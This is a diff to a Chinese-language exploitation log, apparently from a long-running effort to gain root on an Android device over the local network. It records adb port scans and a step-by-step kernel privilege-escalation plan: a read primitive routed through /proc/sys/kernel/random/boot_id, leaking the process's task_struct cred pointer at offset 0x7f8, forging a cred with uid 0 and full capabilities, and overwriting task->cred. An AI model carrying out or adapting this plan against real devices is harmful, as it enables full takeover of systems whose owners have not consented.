@@ -3535,3 +3535,33 @@ empty_zero_page     0x2462000      0x2453000   +0xF000  ✗ 相差 0xF000
 Step1  G12_CLEAN1=1 G12_R1ONLY=1 G12_R1_PC_SB=0x2ff8 G12_R1_RIGHT=0 + WALK_SCHED ⇒ 期望设备存活
 Step2  G12_CLEAN1=1 G12_R1_PC_REL=0x2c4d990 G12_R1_RIGHT_REL=0x2ba5dc8 ⇒ 期望 boot_id 内容变化
 ```
+
+## A244（round 1057）：读通道 + 用 task_struct 做读源的逐步方案（代码已具备）
+
+### 设备确认离线（不是 IP 变了）
+```
+全网段扫 5555：只有 192.168.31.212（本机）与 192.168.31.135（禁止触碰）开放
+ip neigh: 192.168.31.142 → INCOMPLETE（不在线）
+⇒ 必须现场断电重启
+```
+
+### 新增开关
+```
+G12_R1_RIGHT_CUR=<off>  → g_right = g_cur + off     （把读通道指向 task_struct 某字段）
+配合已有：G12_R1_PC_REL=0x2c4d990（boot_id 的 .data 槽）、G12_R1_RIGHT_REL / G12_R1_PC_CUR
+```
+
+### 逐步方案（每步只用到已验证的形状）
+```
+Step A  CLEAN1 自检（靶=栈内）：确认链干净返回、设备存活
+Step B  装读通道：pc_rel=0x2c4d990, right_rel=0x2ba5dc8
+        ⇒ cat /proc/sys/kernel/random/boot_id 内容应变化（证明读到 loggers 处）
+Step C  把读通道指向我们自己的 task_struct.cred 槽：
+        pc_rel=0x2c4d990, G12_R1_RIGHT_CUR=0x7f8
+        · 附带写会把 pc 写进 *(g_cur+0x7f8) ⇒ **本进程的 cred 指针被破坏**
+          ⇒ 之后本进程**不得再发任何 syscall**（纯用户态自旋）
+        · boot_id 读 16B（&task->cred）⇒ 第 2 个 8B = real_cred（未被破坏）⇒ **泄漏真实 cred 地址** ✓
+Step D  用泄漏到的 cred 地址再装一次读通道（指向 cred+0x50 等），读出 user_ns / security 等指针
+Step E  在自控栈上按真实指针拼 fake cred（只改 uid/euid/fsuid=0、caps=全1）
+        + 一次指针写 *(task->cred)=fake ⇒ getuid()==0（判据 B）
+```
